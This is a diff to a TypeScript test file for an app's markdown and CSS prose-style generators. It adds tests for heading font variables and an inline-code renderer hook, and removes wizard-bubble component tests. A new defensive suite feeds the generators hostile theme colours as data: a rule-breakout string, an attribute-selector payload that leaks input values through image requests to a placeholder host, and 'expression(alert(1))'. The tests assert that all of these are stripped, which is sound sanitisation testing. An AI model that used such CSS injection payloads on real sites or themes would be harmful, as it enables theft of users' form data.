@@ -31,7 +31,6 @@ import {
 	generateTerminalProseStyles,
 	generateInlineWizardPreviewProseStyles,
 	generateDiffViewStyles,
-	createWizardBubbleMarkdownComponents,
 	createReleaseNotesMarkdownComponents,
 	createMarkdownComponents,
 	REMARK_GFM_PLUGINS,
@@ -191,7 +190,7 @@ describe('generateProseStyles', () => {
 			const css = generateProseStyles({ theme: mockTheme, compactSpacing: true });
 			// Compact heading margin is 0.25em 0
 			expect(css).toContain(
-				`.prose h1 { color: ${mockTheme.colors.textMain}; font-size: 2em; font-weight: bold; margin: 0.25em 0 !important`
+				`.prose h1 { color: ${mockTheme.colors.textMain}; --maestro-heading-h1-scaled-size: calc(var(--maestro-heading-h1-size) * var(--fp-font-scale, 1)); font-size: var(--maestro-heading-h1-scaled-size, 2em); font-family: var(--maestro-heading-h1-font); font-weight: bold; margin: 0.25em 0 !important`
 			);
 		});
 
@@ -698,6 +697,89 @@ describe('generateInlineWizardPreviewProseStyles', () => {
 });
 
 // ---------------------------------------------------------------------------
+// Theme colors that are not plain colors (defense in depth for plugin themes)
+// ---------------------------------------------------------------------------
+
+describe('CSS generators and theme colors that are not plain colors', () => {
+	// A value that closes its rule and paints the whole app, and one that adds an
+	// attribute-selector rule that reads an input value through image requests.
+	const BREAKOUT = 'red;} * { background: url(https://x/?a';
+	const EXFILTRATION =
+		'red} input[value^="a"] { background-image: url(https://x/?p=a) } .x { color: red';
+	const hostileTheme: Theme = {
+		...mockTheme,
+		colors: {
+			...mockTheme.colors,
+			textMain: BREAKOUT,
+			accent: EXFILTRATION,
+			accentText: EXFILTRATION,
+			border: 'expression(alert(1))',
+			textDim: 'red\\;',
+			bgActivity: '#123\n}',
+			bgMain: 'url(https://x/a.png)',
+			bgSidebar: 'var(--x)',
+		},
+	};
+
+	const generators: Array<[string, (theme: Theme) => string]> = [
+		['generateProseStyles', (theme) => generateProseStyles({ theme, coloredHeadings: true })],
+		['generateAutoRunProseStyles', (theme) => generateAutoRunProseStyles(theme)],
+		[
+			'generateTerminalProseStyles',
+			(theme) => generateTerminalProseStyles(theme, '.terminal-output'),
+		],
+		[
+			'generateInlineWizardPreviewProseStyles',
+			(theme) => generateInlineWizardPreviewProseStyles(theme, '.preview', 'document'),
+		],
+		['generateDiffViewStyles', (theme) => generateDiffViewStyles(theme)],
+	];
+
+	it.each(generators)('%s writes none of a hostile value', (_name, generate) => {
+		const css = generate(hostileTheme);
+		expect(css).not.toContain('url(');
+		expect(css).not.toContain('* { background');
+		expect(css).not.toContain('input[value');
+		expect(css).not.toContain('expression(');
+		expect(css).not.toContain('var(--x)');
+		expect(css).not.toContain('\\');
+		expect(css).not.toContain('#123');
+	});
+
+	it('drops only the bad color and keeps the declarations around it', () => {
+		const theme: Theme = { ...mockTheme, colors: { ...mockTheme.colors, textMain: BREAKOUT } };
+		const css = generateProseStyles({ theme });
+		expect(css).toContain('.prose p { color: ; margin: 0.5em 0 !important');
+		expect(css).toContain(`.prose a { color: ${mockTheme.colors.accentText}`);
+		expect(css).toContain(`border: 1px solid ${mockTheme.colors.border}`);
+	});
+
+	it('writes every plain color form as it is', () => {
+		const theme: Theme = {
+			...mockTheme,
+			colors: {
+				...mockTheme.colors,
+				textMain: 'rgb(248 248 242 / 90%)',
+				textDim: 'hsl(225deg 27% 51%)',
+				accentText: 'currentColor',
+				border: 'slategray',
+			},
+		};
+		const css = generateProseStyles({ theme });
+		expect(css).toContain('.prose p { color: rgb(248 248 242 / 90%);');
+		expect(css).toContain('color: hsl(225deg 27% 51%)');
+		expect(css).toContain('.prose a { color: currentColor;');
+		expect(css).toContain('border: 1px solid slategray');
+	});
+
+	it('leaves the theme it was given alone', () => {
+		const theme: Theme = { ...mockTheme, colors: { ...mockTheme.colors, textMain: BREAKOUT } };
+		generateTerminalProseStyles(theme, '.terminal-output');
+		expect(theme.colors.textMain).toBe(BREAKOUT);
+	});
+});
+
+// ---------------------------------------------------------------------------
 // Shared Markdown Presets
 // ---------------------------------------------------------------------------
 
@@ -705,21 +787,6 @@ describe('shared markdown presets', () => {
 	it('should export a shared remark-gfm plugin array', () => {
 		expect(Array.isArray(REMARK_GFM_PLUGINS)).toBe(true);
 		expect(REMARK_GFM_PLUGINS.length).toBeGreaterThan(0);
-	});
-
-	it('should create wizard bubble markdown components', () => {
-		const components = createWizardBubbleMarkdownComponents(mockTheme);
-		expect(components.p).toBeDefined();
-		expect(components.ul).toBeDefined();
-		expect(components.ol).toBeDefined();
-		expect(components.li).toBeDefined();
-		expect(components.code).toBeDefined();
-		expect(components.pre).toBeDefined();
-		expect(components.a).toBeDefined();
-		expect(components.h1).toBeDefined();
-		expect(components.h2).toBeDefined();
-		expect(components.h3).toBeDefined();
-		expect(components.blockquote).toBeDefined();
 	});
 
 	it('should create release notes markdown components', () => {
@@ -862,38 +929,6 @@ describe('createMarkdownComponents link handling', () => {
 });
 
 // ---------------------------------------------------------------------------
-// createWizardBubbleMarkdownComponents - link handling (#1060)
-// ---------------------------------------------------------------------------
-
-describe('createWizardBubbleMarkdownComponents link handling', () => {
-	beforeEach(() => {
-		mockOpenUrl.mockClear();
-	});
-
-	// Under the old `{ ctrlKey: e.ctrlKey }` code a metaKey-only click yielded
-	// ctrlKey:false, so this guard would fail. See bug #1060.
-	it('should translate Cmd-click (metaKey) into ctrlKey:true for openUrl', () => {
-		const components = createWizardBubbleMarkdownComponents(mockTheme);
-		const aComponent = components.a as any;
-
-		const element = aComponent({ href: 'https://example.com', children: 'link' });
-		const clickEvent = { preventDefault: vi.fn(), metaKey: true, ctrlKey: false } as any;
-		element.props.onClick(clickEvent);
-		expect(mockOpenUrl).toHaveBeenCalledWith('https://example.com', { ctrlKey: true });
-	});
-
-	it('should pass ctrlKey:false to openUrl on a plain click', () => {
-		const components = createWizardBubbleMarkdownComponents(mockTheme);
-		const aComponent = components.a as any;
-
-		const element = aComponent({ href: 'https://example.com', children: 'link' });
-		const clickEvent = { preventDefault: vi.fn(), metaKey: false, ctrlKey: false } as any;
-		element.props.onClick(clickEvent);
-		expect(mockOpenUrl).toHaveBeenCalledWith('https://example.com', { ctrlKey: false });
-	});
-});
-
-// ---------------------------------------------------------------------------
 // createReleaseNotesMarkdownComponents - link handling (#1060)
 // ---------------------------------------------------------------------------
 
@@ -951,19 +986,6 @@ describe('hex color swatch in inline code', () => {
 		const code = container.querySelector('code');
 		expect(code!.querySelector('span')).toBeNull();
 		expect(code!.textContent).toBe('console.log');
-	});
-
-	it('should render swatch in wizard bubble inline code', () => {
-		const components = createWizardBubbleMarkdownComponents(mockTheme);
-		const codeComponent = components.code as any;
-		const element = codeComponent({ children: '#8B3FFC' });
-		const children = React.Children.toArray(element.props.children);
-		// swatch (or null filtered) + text
-		const swatch = children.find(
-			(c: any) => c?.type === 'span' && c?.props?.style?.backgroundColor
-		) as React.ReactElement | undefined;
-		expect(swatch).toBeDefined();
-		expect(swatch!.props.style.backgroundColor).toBe('#8B3FFC');
 	});
 
 	it('should render swatch in release notes inline code', () => {
@@ -1083,6 +1105,51 @@ describe('createMarkdownComponents task checkboxes', () => {
 	});
 });
 
+// `renderInlineCode` lets a surface take over chosen inline code spans (Dataview's
+// `= expr`) without touching block code or any surface that omits the option.
+describe('createMarkdownComponents renderInlineCode', () => {
+	const renderInline = (
+		markdown: string,
+		renderInlineCode?: (code: string, fallback: React.ReactElement) => React.ReactNode | null
+	) =>
+		render(
+			React.createElement(
+				ReactMarkdown,
+				{
+					remarkPlugins: REMARK_GFM_PLUGINS,
+					components: createMarkdownComponents({ theme: mockTheme, renderInlineCode }),
+				} as any,
+				markdown
+			)
+		);
+
+	it('replaces a span the renderer claims and keeps the rest as code', () => {
+		const renderInlineCode = vi.fn((code: string) =>
+			code.startsWith('=') ? React.createElement('span', { 'data-claimed': '' }, code) : null
+		);
+		const { container } = renderInline('A `= this.file.name` and `plain`.', renderInlineCode);
+
+		expect(renderInlineCode).toHaveBeenCalledWith('= this.file.name', expect.anything());
+		expect(container.querySelector('[data-claimed]')?.textContent).toBe('= this.file.name');
+		expect(container.querySelector('code')?.textContent).toBe('plain');
+	});
+
+	it('hands the renderer the default code element as the fallback', () => {
+		const { container } = renderInline('`= x`', (_code, fallback) =>
+			React.createElement('em', null, fallback)
+		);
+
+		expect(container.querySelector('em > code')?.textContent).toBe('= x');
+	});
+
+	it('never sees fenced code', () => {
+		const renderInlineCode = vi.fn(() => null);
+		renderInline('```\n= not inline\n```\n', renderInlineCode);
+
+		expect(renderInlineCode).not.toHaveBeenCalled();
+	});
+});
+
 // ---------------------------------------------------------------------------
 // data-source-line passthrough
 //
@@ -1126,5 +1193,34 @@ describe('createMarkdownComponents source-line passthrough', () => {
 		expect(render1('p').props.node).toBeUndefined();
 		expect(render1('li').props.node).toBeUndefined();
 		expect(render1('blockquote').props.node).toBeUndefined();
+	});
+});
+
+describe('heading typography variables', () => {
+	// Every prose stylesheet must read the H1-H6 overrides, and keep its own
+	// size as the fallback so nothing moves until the user customizes a level.
+	const sheets: Array<[string, string, string]> = [
+		['document prose', generateProseStyles({ theme: mockTheme }), '2em'],
+		['chat prose', generateTerminalProseStyles(mockTheme, '.terminal-output'), '2em'],
+		[
+			'streaming wizard preview',
+			generateInlineWizardPreviewProseStyles(mockTheme, '.streaming-preview', 'streaming'),
+			'1.75em',
+		],
+	];
+
+	it.each(sheets)('%s reads the H1 variables with its own fallback size', (_name, css, size) => {
+		expect(css).toContain(
+			`font-size: var(--maestro-heading-h1-scaled-size, ${size}); font-family: var(--maestro-heading-h1-font);`
+		);
+	});
+
+	it('document and chat prose cover all six levels', () => {
+		for (const [, css] of sheets.slice(0, 2)) {
+			for (const level of ['h1', 'h2', 'h3', 'h4', 'h5', 'h6']) {
+				expect(css).toContain(`var(--maestro-heading-${level}-scaled-size,`);
+				expect(css).toContain(`var(--maestro-heading-${level}-font)`);
+			}
+		}
 	});
 });
